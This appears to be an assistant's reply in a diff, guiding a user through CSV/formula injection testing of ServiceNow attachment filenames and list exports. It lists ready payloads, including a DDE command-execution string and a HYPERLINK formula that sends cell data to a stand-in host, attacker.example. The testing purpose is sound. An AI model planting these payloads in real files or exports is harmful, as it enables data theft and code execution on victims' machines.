@@ -1,0 +1,29 @@
+CSV/Formula Injection testing — relevant here since you've been working with attachment filenames and list exports in ServiceNow. The idea: if a field you control (filename, title, a form field) gets exported to CSV/Excel and opened by a victim, a formula-prefixed value can execute in their spreadsheet app.
+
+Core payloads to test (prefix the filename or form field value with one of these):
+
+=1+1
+=cmd|' /C calc'!A0
+=HYPERLINK("http://attacker.example/leak?d="&A1,"Click here")
++1+1
+-1+1
+@SUM(1+1)
+
+What each demonstrates:
+
+=1+1 — simplest check: if the exported CSV cell shows 2 instead of the literal text =1+1 when opened in Excel/Sheets/LibreOffice, formula execution is confirmed.
+=cmd|' /C calc'!A0 — classic DDE (Dynamic Data Exchange) payload for older Excel versions; triggers a prompt to run a command (calc.exe as a safe PoC) — shows potential for RCE on a victim's machine, though modern Excel has DDE disabled by default (good to note either way in the report).
+=HYPERLINK(...) — the most practical real-world impact: silently exfiltrates data from the victim's spreadsheet (e.g. other cell values) to an attacker-controlled URL when they click the generated link, or auto-fetches in some configurations.
++/-/@ prefixes — some spreadsheet apps also treat these as formula triggers, worth testing since = alone is sometimes blocklisted while these aren't.
+
+How to test it in your ServiceNow context:
+
+Upload/rename a file with one of these as the filename (e.g. =1+1.pdf) — same place you tested the XSS filename payloads.
+Find the export feature for that list (attachment list, incident list, etc. — usually a CSV/Excel export button).
+Export, open the resulting file in Excel/LibreOffice, and check whether the cell evaluates as a formula or displays as literal text.
+
+Also worth checking:
+
+Does the app sanitize CSV export at all (e.g. prefixing risky values with a single quote ' or wrapping in ="..." to neutralize it)? Many platforms patch this specifically — if ServiceNow strips/escapes leading =/+/-/@ in exports, that's a clean negative result.
+Test in multiple export formats if available (CSV vs. native XLSX export) — they sometimes have different/inconsistent sanitization.
+Check other user-controlled fields beyond filename that end up in the same exportable list (short description, comments, user profile fields) — any of these reaching a CSV export is a separate instance of the same bug class.
